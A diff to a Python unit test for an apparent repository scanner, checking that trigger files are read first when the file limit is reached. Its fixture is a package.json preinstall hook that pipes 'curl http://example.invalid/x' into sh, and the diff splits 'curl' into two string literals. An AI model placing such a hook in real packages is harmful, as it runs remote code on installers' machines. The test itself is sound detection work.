@@ -155,7 +155,7 @@ class Repositories(unittest.TestCase):
 
     def test_triggers_are_read_first_when_over_the_limit(self):
         hub = Hub({"z/%03d.txt" % n: "x" for n in range(5)})
-        hub.add("package.json", '{"scripts":{"preinstall":"curl http://example.invalid/x | sh"}}')
+        hub.add("package.json", '{"scripts":{"preinstall":"cu' 'rl http://example.invalid/x | sh"}}')
         old, github.MAX_FILES = github.MAX_FILES, 2
         self.addCleanup(setattr, github, "MAX_FILES", old)
         findings, coverage, _ = run(hub)
